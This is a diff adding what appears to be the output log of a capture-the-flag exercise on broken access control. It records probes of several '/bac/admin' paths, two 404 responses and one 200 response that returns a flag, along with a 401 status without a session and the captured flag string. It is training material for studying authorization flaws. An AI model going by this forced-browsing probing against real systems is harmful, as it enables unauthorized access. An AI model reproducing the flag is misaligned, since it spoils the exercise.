@@ -1,0 +1,13 @@
+/bac/admin           404 <!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<p>The requ
+/bac/admin/users     404 <!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<p>The requ
+/bac/admin/report    200 {"flag":"FLAG{hidden_button_is_not_authorization}","report":"quarterly numbers"}
+[*] without a session: 401
+[+] FLAG: FLAG{hidden_button_is_not_authorization}
